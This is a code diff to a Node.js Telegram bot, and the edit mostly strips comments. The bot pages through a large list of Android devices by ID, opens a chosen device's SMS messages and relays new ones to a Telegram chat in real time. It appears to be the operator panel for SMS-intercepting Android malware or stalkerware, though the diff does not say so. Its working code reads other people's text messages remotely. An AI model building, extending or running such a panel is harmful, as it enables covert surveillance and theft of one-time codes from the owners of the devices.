@@ -26,7 +26,7 @@ const DEVICES_PER_PAGE = 100;
 const DATA_FILE = path.join(__dirname, 'monitoring_data.json');
 
 let monitoringSession = null;
-let allDevicesList = []; // Store all devices sorted
+let allDevicesList = [];
 let currentDeviceId = null;
 let eventSource = null;
 let lastSmsTimestamp = 0;
@@ -88,7 +88,7 @@ bot.command('start', async (ctx) => {
     { parse_mode: 'Markdown' }
   );
   
-  await fetchAndShowDevices(ctx, 1); // Start from page 1
+  await fetchAndShowDevices(ctx, 1);
 });
 
 bot.command('devices', async (ctx) => {
@@ -131,13 +131,12 @@ async function fetchAndShowDevices(ctx, page = 1) {
     // Sort: Online devices first, then offline
     devices.sort((a, b) => {
       if (a.online === b.online) {
-        // If same status, sort by ID
         return a.id.localeCompare(b.id);
       }
-      return a.online ? -1 : 1; // Online first
+      return a.online ? -1 : 1;
     });
     
-    allDevicesList = devices; // Store for pagination
+    allDevicesList = devices;
     
     // Calculate pagination
     const totalDevices = devices.length;
@@ -152,7 +151,7 @@ async function fetchAndShowDevices(ctx, page = 1) {
     
     for (let i = 0; i < pageDevices.length; i++) {
       const device = pageDevices[i];
-      const globalIndex = startIndex + i + 1; // Global device number
+      const globalIndex = startIndex + i + 1;
       const statusEmoji = device.online ? '🟢' : '🔴';
       const shortId = device.id.length > 12 ? device.id.substring(0, 12) + '...' : device.id;
       const buttonText = `${globalIndex}. ${statusEmoji} ${shortId}`;
@@ -177,7 +176,6 @@ async function fetchAndShowDevices(ctx, page = 1) {
       buttons.push(navButtons);
     }
     
-    // Add page indicator
     buttons.push([Markup.button.callback(`📄 Page ${currentPage} of ${totalPages} (${totalDevices} devices)`, 'noop')]);
     
     const messageText = `📱 *Select a device (Android ID):*\n` +
@@ -203,7 +201,7 @@ bot.action(/page_(\d+)/, async (ctx) => {
 });
 
 bot.action('noop', async (ctx) => {
-  await ctx.answerCbQuery(); // Do nothing for page indicator button
+  await ctx.answerCbQuery();
 });
 
 bot.action(/select_(.+)/, async (ctx) => {
@@ -285,7 +283,6 @@ bot.action(/view_sms_(.+)/, async (ctx) => {
     });
   } catch (error) {
     ctx.reply(`❌ Error: ${error.message}`);
-);
   }
 });
 
@@ -304,7 +301,6 @@ bot.action(/start_monitor_(.+)/, async (ctx) => {
 async function startRealtimeMonitoring(chatId, deviceId) {
   monitoringSession = { chatId, deviceId, startedAt: Date.now() };
   
-  // First fetch and show the latest SMS immediately
   try {
     const res = await fetch(buildUrl(`user_sms/${deviceId}`));
     const smsData = await res.json();
@@ -340,7 +336,6 @@ async function startRealtimeMonitoring(chatId, deviceId) {
     await bot.telegram.sendMessage(chatId, '📡 *Monitoring started!*\nWaiting for new SMS...', { parse_mode: 'Markdown' });
   }
   
-  // Now start SSE for real-time updates
   const streamUrl = buildStreamUrl(`user_sms/${deviceId}`);
   console.log('Connecting to:', streamUrl);
   
@@ -359,7 +354,6 @@ async function startRealtimeMonitoring(chatId, deviceId) {
         if (!sms || typeof sms !== 'object') return;
         const ts = sms.timestamp || 0;
         
-        // Only show if newer than last timestamp
         if (ts > lastSmsTimestamp) {
           lastSmsTimestamp = ts;
           saveSession();
